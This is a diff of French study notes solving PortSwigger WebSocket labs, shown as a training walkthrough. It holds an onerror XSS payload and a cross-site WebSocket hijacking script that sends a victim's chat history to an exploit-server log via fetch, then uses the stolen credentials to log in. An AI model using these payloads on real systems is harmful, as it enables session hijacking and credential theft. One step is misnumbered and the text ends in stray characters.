@@ -129,17 +129,38 @@ X-Forwarded-For: 1.1.1.1
 4. Toujours dans la requête du Repeater (celle avec X-Forwarded-For: 1.1.1.1), clic droit → Send to Repeater as WebSocket (ou "Upgrade to WebSocket" selon la version de Burp).
 5. Dans le nouvel onglet WebSocket, le handshake porte déjà X-Forwarded-For: 1.1.1.1. Cliquer Connect. Le serveur répond 101 Switching Protocols.
 6. Dans la zone Message du Repeater WS, envoyer :
+```html
 <img src=1 onerror='alert(1)'>
-7. Le lab bascule en Solved dès que le bot support agent lit le transcript.
+```
+1. Le lab bascule en Solved dès que le bot support agent lit le transcript.
 
+### Lab: Cross-site WebSocket hijacking
 
-
-
-
-## Liens
-- [[XSS]]
-- [[DOM-based]]
-- [[CSRF]]
-
-
-### dzd
+This online shop has a live chat feature implemented using WebSockets.
+To solve the lab, use the exploit server to host an HTML/JavaScript payload that uses a cross-site WebSocket hijacking attack to exfiltrate the victim's chat history, then use this gain access to their account.
+**Solution**
+ Reconnaissance du handshake
+1. Dans Burp browser, ouvrir le lab et cliquer "Live chat". Envoyer un message bidon.
+2. Dans Proxy > WebSockets history, repérer la connexion `wss://<LAB-ID>.web-security-academy.net/chat`.
+3. Dans Proxy > HTTP history, retrouver la requête `GET /chat` qui porte le handshake (réponse `101 Switching Protocols`). Vérifier qu'elle contient uniquement `Cookie: session=...` comme marqueur d'identité : pas de jeton CSRF, pas de header personnalisé, pas de valeur imprévisible dans la query. C'est la condition d'exploitation du CSWSH.
+4. Observer dans WebSockets history le trafic qui suit l'ouverture. Dès que la connexion s'établit, le client envoie `READY` et le serveur renvoie en rafale les anciens messages du transcript. C'est ce rejeu qu'on va voler.
+**Payload sur l'exploit server**
+5. Aller sur l'exploit server et coller dans Body :
+```html
+<script>
+    var ws = new WebSocket('wss://<LAB-ID>.web-security-academy.net/chat');
+    ws.onopen = function() {
+        ws.send("READY");
+    };
+    ws.onmessage = function(event) {
+        fetch('https://<EXPLOIT-SERVER-ID>.exploit-server.net/log?msg=' + encodeURIComponent(event.data));
+    };
+</script>
+```
+6. Remplacer `<LAB-ID>` par l'host du lab et `<EXPLOIT-SERVER-ID>` par celui de l'exploit server. Store.
+7. Cliquer View exploit depuis ton propre navigateur pour valider que la WS s'ouvre et que `fetch` ne plante pas. Tu n'as pas la session de carlos, donc le transcript renvoyé sera vide, c'est normal.
+**Livraison et récupération**
+8. Cliquer Deliver exploit to victim. La victime (bot authentifié) charge la page, son navigateur ouvre la WS vers `/chat` et le cookie `session=` part avec le handshake cross-site : c'est tout le mécanisme du CSWSH. Le serveur rejoue tout le transcript, chaque message est pushé vers `/log` de l'exploit server.
+9. Ouvrir Access log de l'exploit server. Chercher les lignes `GET /log?msg=...`. Décoder l'URL-encode (dans Burp : Decoder, ou clic droit > Convert selection > URL > URL-decode).
+10. Dans le transcript décodé, un message contient les identifiants de carlos (le bot support fait rappeler à l'utilisateur son nom d'utilisateur et son mot de passe au début du chat, c'est la mécanique du lab).
+11. Aller sur `/login`, s'authentifier avec `carlos` + le mot de passe trouvé. Le lab passe en Solved.ùm:*l;p
